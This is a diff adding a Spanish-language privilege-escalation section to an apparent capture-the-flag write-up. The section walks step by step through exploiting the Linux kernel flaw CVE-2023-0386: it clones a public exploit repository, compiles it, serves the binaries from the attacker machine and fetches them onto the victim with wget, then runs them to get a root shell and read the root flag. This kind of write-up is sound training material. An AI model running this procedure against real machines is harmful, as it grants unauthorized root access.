@@ -127,3 +127,33 @@ Bash
 
 su admin
 # (Introducimos la contraseña encontrada)
+
+/////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////
+
+Para root
+
+. Clonar y compilar en máquina atacante 
+git clone https://github.com/xkaneiki/CVE-2023-0386 && cd CVE-2023-0386
+
+2. Instalar dependencias y ajustar Makefile 
+sudo apt install libfuse-dev libcap-dev gcc -y 
+Quitar flag -static de fuse.c · Agregar #include <unistd.h>
+
+3. Compilar 
+make all → genera: fuse, exp, gc
+
+4. Transferir binarios a la víctima 
+Atacante: python3 -m http.server 8080 
+Víctima: wget http://<IP>:8080/fuse exp gc → chmod +x
+
+5. Preparar directorios en la víctima 
+mkdir -p ovlcap/lower ovlcap/upper ovlcap/work 
+(sin este paso fuse falla con "No such file or directory")
+
+6. Ejecutar el exploit (una sola terminal) 
+./fuse ./ovlcap/lower ./gc & (con & en background) 
+sleep 2 && ./exp
+
+7. Shell como root + capturar flag 
+./ovlcap/upper/file → uid=0(root) 
+cat /root/root.txt
